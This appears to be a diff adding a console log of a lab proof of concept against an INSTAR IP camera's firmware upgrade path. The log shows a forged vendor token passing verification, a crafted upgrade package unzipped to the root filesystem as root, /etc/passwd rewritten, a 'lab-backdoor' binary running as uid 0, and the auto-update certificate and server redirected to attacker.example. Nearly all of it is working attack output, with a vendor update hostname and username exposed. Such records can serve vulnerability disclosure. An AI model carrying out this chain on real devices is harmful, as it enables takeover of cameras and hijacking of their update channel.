@@ -1,0 +1,75 @@
+[    0.013085] CPU0: Spectre v2: firmware did not set auxiliary control register IBE bit, system vulnerable
+[    0.056304] /cpus/cpu@0 missing clock-frequency property
+Linux INSTAR-LAB 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l GNU/Linux
+[lab] guest mode poc; uid=0
+-rw-r--r--    1 root     root            30 Dec 28 22:01 /etc/passwd
+-rwxr-xr-x    1 root     root          1543 Dec 28 22:01 /mnt/mtd/ipc/allexit.sh
+-rwxr-xr-x    1 root     root          4888 Dec 28 22:01 /mnt/mtd/ipc/upgrade
+[lab] before: auto-update trust anchor and client configuration
+16056162c63424c2d3586d08f5b79a2e0cc81554bc0572d5ba5b345d6d3614c6  cert/autoupdate.crt
+026b2465903ca7e68bb206f48b743c926176fbe6c9fec0831e035cf97471f925  update/config
+host_address       = updateserver-rep.instar.de
+user               = instar
+pass               = <redacted: vendor value, see update/config>
+MIIGDjCCA/agAwIBAgIJAONnXXzhtf5RMA0GCSqGSIb3DQEBCwUAMIGbMQswCQYD
+[lab] ---- 1. vendor token check: verify(type=0x1002, token) called through the entry-point stub ----
+upload: verify vendor(SE) succeed.
+[lab] ipc_server.vfy.vendor -> exit=0
+upload: verify vendor(PWN) succeed.
+[lab] ipc_server.vfy.forged -> exit=0
+upload: verify flag(0x46567869) error!
+[lab] ipc_server.vfy.badflag -> exit=255
+[lab] ---- 2. stage the crafted package where upgrade.cgi stores it, then run the vendor installer ----
+-rw-r--r--    1 root     root          1086 Dec 28 22:02 /mnt/mtd/ipc/tmpfs/upgrade.zip
+[lab] last 128 bytes of the staged package == forged token
+[lab] before install: /etc/passwd and /mnt/mtd/ipc/lab-backdoor
+root:x:0:0:root:/root:/bin/sh
+ls: /mnt/mtd/ipc/lab-backdoor: No such file or directory
+e8c559cfc60f5349b5748cd803fb1d2ac45e3d908b98ab0987d0b616741ca49d  /mnt/mtd/ipc/upgrade
+[lab] ipc_server worker thread (0x2962c): cp -f /mnt/mtd/ipc/upgrade tmpfs/upgrade; system(tmpfs/upgrade)
+e8c559cfc60f5349b5748cd803fb1d2ac45e3d908b98ab0987d0b616741ca49d  /mnt/mtd/ipc/tmpfs/upgrade
+killall: ipc_server: no process killed
+killall: adsl_cron.sh: no process killed
+sh: can't kill pid 109: No such process
+sh: can't kill pid 113: No such process
+sh: can't kill pid 117: No such process
+sh: can't kill pid 121: No such process
+sh: can't kill pid 125: No such process
+sh: can't kill pid 129: No such process
+sh: can't kill pid 133: No such process
+sh: can't kill pid 137: No such process
+sh: can't kill pid 141: No such process
+sh: can't kill pid 145: No such process
+sh: can't kill pid 149: No such process
+sh: can't kill pid 153: No such process
+sh: can't kill pid 157: No such process
+sh: can't kill pid 161: No such process
+sh: can't kill pid 165: No such process
+cat: can't open '/mnt/mtd/ipc/conf/config_platform.ini': No such file or directory
+rm: can't remove '/mnt/mtd/ipc/tmpfs/*.jpg': No such file or directory
+rm: can't remove '/mnt/mtd/ipc/tmpfs/*.avi': No such file or directory
+rm: can't remove '/mnt/mtd/ipc/tmpfs/*.264': No such file or directory
+mv /mnt/mtd/ipc/web /mnt/mtd/ipc/tmpfs/
+upgrade: unzip -o /mnt/mtd/ipc/tmpfs/upgrade.zip -d /
+Archive:  /mnt/mtd/ipc/tmpfs/upgrade.zip
+  inflating: etc/passwd
+  inflating: mnt/mtd/ipc/web/web.ini
+  inflating: mnt/mtd/ipc/lab-backdoor
+  inflating: mnt/mtd/ipc/cert/autoupdate.crt
+  inflating: mnt/mtd/ipc/update/config
+!!!===feeddog_proc() exit===!!!
+[lab] upgrade -> exit=0
+[lab] after install: files written from the crafted package
+root:labpwn:0:0:root:/root:/bin/sh
+-rwx--x--x    1 root     root            72 Dec 28 22:02 /mnt/mtd/ipc/lab-backdoor
+-rwx--x--x    1 root     root            38 Dec 28 22:02 /mnt/mtd/ipc/web/web.ini
+lab-backdoor: running with uid 0 on INSTAR-LAB
+[lab] after: auto-update trust anchor and client configuration
+4989ce249b592f544af9be4fd27f131f78b408ffd09a7376e51b18d1344dad01  cert/autoupdate.crt
+e36c9e0b83904f907633e809dc947bf03e85db449e764816835f7f6849442ce3  update/config
+host_address = attacker.example
+user = lab
+pass = replaced-by-forged-package
+LAB-ATTACKER-CA (placeholder text, not a certificate)
+[lab] poc done
+[   23.144095] reboot: Power down
